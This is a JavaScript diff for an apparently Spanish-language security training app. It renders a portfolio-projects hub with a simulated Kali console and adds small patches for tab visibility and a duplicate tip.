+        '\x3c/div>',
+        '\x3cdiv style="display:grid; grid-template-columns:1fr 1.15fr; gap:1rem; align-items:start;">',
+        '  \x3cdiv class="panel" style="border-color:#22c55e;">',
+        `    \x3cdiv class="panel-title">\x3cspan style="color:#4ade80;">📋 Alcance &amp; Entregable del Proyecto\x3c/span>\x3cspan class="badge ${isDone ? 'badge-closed' : 'badge-open'}">${isDone ? '✅ En Portafolio' : `${Math.min(projStepIdx, proj.steps.length)}/${proj.steps.length} Pasos`}\x3c/span>\x3c/div>`,
+        `    \x3cp style="font-size:0.83rem; color:#e2e8f0; line-height:1.5; margin-bottom:0.65rem;">${proj.desc}\x3c/p>`,
+        `    \x3cdiv class="spec-card-box" style="margin-bottom:0.65rem;">\x3ch4 style="color:#38bdf8;">🎯 Temas Clave\x3c/h4>\x3cdiv style="font-size:0.78rem; color:#cbd5e1;">${proj.topics}\x3c/div>\x3c/div>`,
+        `    \x3cdiv class="spec-card-box" style="margin-bottom:0.75rem; border-color:#f59e0b;">\x3ch4 style="color:#fbbf24;">📄 Entregable Técnico Esperado\x3c/h4>\x3cdiv style="font-size:0.78rem; color:#fde68a;">${proj.deliverable}\x3c/div>\x3c/div>`,
+        isDone
+          ? '\x3cdiv class="tuning-alert tuning-alert-ok">\x3cstrong>🏆 ¡Proyecto Completado y Registrado en tu Portafolio / CV!\x3c/strong>\x3cbr>Ya puedes verlo exportado al abrir el botón superior \x3cstrong>📄 Portafolio / CV\x3c/strong>.\x3c/div>'
+          : `\x3cbutton type="button" class="btn btn-green" style="width:100%; justify-content:center;" onclick="completePracticalProject('${proj.id}')">✅ Finalizar Proyecto y Añadir al Portafolio (+${proj.xp} XP)\x3c/button>`,
+        '  \x3c/div>',
+        '  \x3cdiv class="panel">',
+        '    \x3cdiv class="panel-title">\x3cspan>💻 Laboratorio Kali Linux del Proyecto\x3c/span>\x3cspan style="font-size:0.75rem; color:#38bdf8;">Usa TAB para autocompletar\x3c/span>\x3c/div>',
+        `    \x3cpre id="projConsoleTerm" style="background:#050811; border:1px solid #1e293b; border-radius:8px; padding:0.75rem; font-family:Consolas,monospace; font-size:0.78rem; color:#cbd5e1; height:240px; overflow-y:auto; white-space:pre-wrap; margin-bottom:0.5rem;">${projConsoleLogs.join('\n')}\x3c/pre>`,
+        '    \x3cdiv style="display:flex; gap:0.4rem; margin-bottom:0.75rem;">',
+        `      \x3cinput type="text" id="projCmdInput" placeholder="Escribe el comando del Paso ${Math.min(projStepIdx + 1, proj.steps.length)}..." onkeydown="if(event.key==='Enter') execProjectConsoleCommand();" />`,
+        '      \x3cbutton type="button" class="btn btn-primary" onclick="execProjectConsoleCommand()">Ejecutar\x3c/button>',
+        '    \x3c/div>',
+        '    \x3cdiv class="xray-console-card" style="margin-top:0;">',
+        '      \x3cdiv class="xray-console-header">',
+        `        \x3cstrong style="color:#38bdf8; font-size:0.84rem;">🩻 X-Ray del Proyecto — Paso ${Math.min(projStepIdx + 1, proj.steps.length)}/${proj.steps.length}\x3c/strong>`,
+        `        \x3cspan class="xray-cmd-badge">${curStep.cmd.split(' ')[0]}\x3c/span>`,
+        '      \x3c/div>',
+        '      \x3cdiv class="xray-step-grid">',
+        `        \x3cdiv class="xray-step-item xray-step-what">\x3cstrong>1. 🎯 Acción a ejecutar:\x3c/strong>\x3cspan>\x3ccode style="color:#fde047;">${curStep.cmd}\x3c/code>\x3c/span>\x3c/div>`,
+        `        \x3cdiv class="xray-step-item xray-step-watch">\x3cstrong>2. 🔍 Explicación técnica:\x3c/strong>\x3cspan>${prevStep.xray}\x3c/span>\x3c/div>`,
+        '      \x3c/div>',
+        '    \x3c/div>',
+        '  \x3c/div>',
+        '\x3c/div>'
+      ].join('\n');
+
+      setTimeout(() => {
+        const term = document.getElementById('projConsoleTerm');
+        if (term) term.scrollTop = term.scrollHeight;
+      }, 20);
+      return;
+    }
+
+    view.innerHTML = [
+      '\x3cdiv class="siem-banner" style="background:linear-gradient(90deg,#062016,#0f172a); border-color:#22c55e;">',
+      '  \x3cdiv>',
+      `    \x3cstrong style="color:#4ade80; font-size:1rem;">🛠️ Proyectos Prácticos de Portafolio (${doneCount}/${pool.length} Completados)\x3c/strong>`,
+      '    \x3cdiv style="font-size:0.8rem; color:#cbd5e1;">Implementaciones completas end-to-end (Nmap, Juice Shop, John the Ripper, Cowrie Honeypot, Aircrack-ng, Phishing, DVWA SQLi) y generador infinito.\x3c/div>',
+      '  \x3c/div>',
+      '  \x3cbutton type="button" class="btn btn-green" onclick="generateInfinitePracticalProject()">♾️ Generar Nuevo Proyecto Infinito\x3c/button>',
+      '\x3c/div>',
+      '\x3cdiv style="display:grid; grid-template-columns:repeat(auto-fill, minmax(310px, 1fr)); gap:0.8rem;">',
+      pool.map(p => {
+        const solved = !!state.projectsCompleted[p.id];
+        return [
+          `\x3cdiv class="spec-card-box" style="margin-bottom:0; border-color:${solved ? '#22c55e' : '#1e293b'}; display:flex; flex-direction:column; justify-content:space-between;">`,
+          '  \x3cdiv>',
+          '    \x3cdiv style="display:flex; justify-content:space-between; align-items:center; margin-bottom:0.45rem;">',
+          `      \x3cspan class="badge ${solved ? 'badge-closed' : 'badge-progress'}">${solved ? '✅ Completado en CV' : p.id}\x3c/span>`,
+          `      \x3cspan style="font-size:0.75rem; color:#fbbf24; font-weight:700;">+${p.xp} XP\x3c/span>`,
+          '    \x3c/div>',
+          `    \x3ch4 style="color:#fff; font-size:0.92rem; margin-bottom:0.35rem;">${p.icon} ${p.title}\x3c/h4>`,
+          `    \x3cp style="font-size:0.77rem; color:#cbd5e1; line-height:1.45; margin-bottom:0.45rem;">${p.desc}\x3c/p>`,
+          `    \x3cdiv style="font-size:0.72rem; color:#7dd3fc; margin-bottom:0.2rem;">\x3cstrong>Temas clave:\x3c/strong> ${p.topics}\x3c/div>`,
+          `    \x3cdiv style="font-size:0.72rem; color:#a7f3d0; margin-bottom:0.55rem;">\x3cstrong>Herramientas:\x3c/strong> ${p.tools}\x3c/div>`,
+          '  \x3c/div>',
+          `  \x3cbutton type="button" class="btn btn-sm ${solved ? 'btn-primary' : 'btn-green'}" style="width:100%; justify-content:center;" onclick="openPracticalProjectRoom('${p.id}')">${solved ? '🔄 Repetir Proyecto' : '🚀 Iniciar Proyecto Práctico'}</x3c/button>`,
+          '\x3c/div>'
+        ].join('\n');
+      }).join('\n'),
+      '\x3c/div>'
+    ].join('\n');
+  };
+})();
+/* ============================================================================
+   FIX: ELIMINAR SUGERENCIA OSINT DUPLICADA EN LA PARTE INFERIOR DEL X-RAY
+   ============================================================================ */
+(function removeBottomDuplicateOsintTip() {
+  const style = document.createElement('style');
+  style.textContent = '.osint-smart-bulb-tip { display: none !important; }';
+  document.head.appendChild(style);
+})();
+/* ============================================================================
+   FIX: FORZAR RENDERIZADO Y VISIBILIDAD DE "🛠️ PROYECTOS (PORTAFOLIO)"
+   ============================================================================ */
+(function fixProjectsTabVisibility() {
+  const projBtn = document.getElementById('tabBtnProjects');
+  if (!projBtn) return;
+
+  projBtn.onclick = function (e) {
+    if (e) e.stopPropagation();
+
+    // Desactivar todas las demás pestañas y ocultar sus vistas
+    document.querySelectorAll('.mode-tab').forEach(t => t.classList.remove('active'));
+    projBtn.classList.add('active');
+
+    ['viewSiem', 'viewAcademy', 'viewSpecialized', 'viewMalware', 'viewPentest', 'viewThmGames'].forEach(id => {
+      const el = document.getElementById(id);
+      if (el) el.style.display = 'none';
+    });
+
+    const pView = document.getElementById('viewProjects');
+    if (pView) {
+      pView.style.display = 'block';
+      if (typeof window.renderPracticalProjectsHub === 'function') {
+        window.renderPracticalProjectsHub();
+      }
+    }
+  };
+})();
+/* ============================================================================
+   FIX DEFINITIVO: RENDERIZADO COMPLETO DE "🛠️ PROYECTOS (PORTAFOLIO)"
+   ============================================================================ */
+(function fixPracticalProjectsCompleteRender() {
+  state.projectsCompleted = state.projectsCompleted || state.completedProjects || {};
+
+  // Asegurar que exista el contenedor #viewProjects dentro de .container
+  const container = document.querySelector('.container');
+  let pView = document.getElementById('viewProjects');
+  if (container && !pView) {
+    pView = document.createElement('div');
+    pView.id = 'viewProjects';
+    pView.style.display = 'none';
+    container.appendChild(pView);
+  }
+
+  // Completar propiedad "deliverable" en los proyectos base si faltaba
+  if (typeof window.getAllProjectsPool === 'function') {
+    window.getAllProjectsPool().forEach(p => {
+      if (!p.deliverable) {
+        p.deliverable = `Documentar evidencias técnicas ejecutadas con (${p.tools}), capturas de consola y plan de mitigación para ${p.topics}.`;
+      }
+    });
+  }
+
+  // Conectar clic directo en la pestaña "🛠️ Proyectos (Portafolio)"
+  const projBtn = document.getElementById('tabBtnProjects');
+  if (projBtn) {
+    projBtn.onclick = function (e) {
+      if (e) e.stopPropagation();
+
+      document.querySelectorAll('.mode-tab').forEach(t => t.classList.remove('active'));
+      projBtn.classList.add('active');
+
+      ['viewSiem', 'viewAcademy', 'viewSpecialized', 'viewMalware', 'viewPentest', 'viewThmGames'].forEach(id => {
+        const el = document.getElementById(id);
+        if (el) el.style.display = 'none';
+      });
+
+      const targetView = document.getElementById('viewProjects');
+      if (targetView) {
+        targetView.style.display = 'block';
+        if (typeof window.renderPracticalProjectsHub === 'function') {
+          window.renderPracticalProjectsHub();
+        }
+      }
+    };
+  }
+
+  // Si la pestaña Proyectos ya estaba seleccionada al recargar, renderizarla de inmediato
+  if (projBtn && projBtn.classList.contains('active') && pView) {
+    pView.style.display = 'block';
+    if (typeof window.renderPracticalProjectsHub === 'function') {
+      window.renderPracticalProjectsHub();
+    }
   }
 })();
